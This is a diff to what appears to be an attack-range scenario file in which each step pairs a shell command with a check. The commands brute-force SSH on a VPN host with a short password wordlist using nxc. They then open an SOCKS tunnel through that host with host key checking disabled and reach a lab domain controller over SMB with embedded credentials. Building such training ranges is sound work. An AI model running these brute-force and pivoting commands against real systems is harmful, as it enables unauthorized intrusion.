@@ -3,7 +3,7 @@
     {
       "title": "Guess the password of the VPN machine",
       "on_node": "affiliate",
-      "command": "printf '%s\\n' 123456 password letmein vpn2024 qwerty welcome root changeme fortinet cisco admin > /tmp/words.txt; nxc ssh vpn-edge -u admin -p /tmp/words.txt | tee /tmp/guess.txt",
+      "command": "printf '%s\\n' 123456 password vpn2024 welcome root fortinet admin > /tmp/words.txt; nxc ssh vpn-edge -u admin -p /tmp/words.txt | tee /tmp/guess.txt",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
@@ -31,7 +31,7 @@
     {
       "title": "Use the VPN machine as a bridge to the domain controller",
       "on_node": "affiliate",
-      "command": "pkill -f '[1]27.0.0.1:1080'; sshpass -p admin ssh -f -N -D 127.0.0.1:1080 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=ERROR admin@vpn-edge </dev/null >/dev/null 2>&1; sleep 2; proxychains4 -q -f /etc/proxychains-lab.conf nxc smb lab-dc -d labforge.local -u svc-vpn -p 'VpnBind!2024' | tee /tmp/dc.txt",
+      "command": "pkill -f '[1]27.0.0.1:1080'; sshpass -p admin ssh -f -N -D 127.0.0.1:1080 -E /tmp/tunnel.log -o ExitOnForwardFailure=yes -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o LogLevel=VERBOSE admin@vpn-edge </dev/null >/dev/null 2>&1; echo tunnel: exit $?; sleep 2; proxychains4 -q -f /etc/proxychains-lab.conf nxc smb lab-dc -d labforge.local -u svc-vpn -p 'VpnBind!2024' | tee /tmp/dc.txt; tail -4 /tmp/tunnel.log",
       "verify": {
         "kind": "exec",
         "on_node": "affiliate",
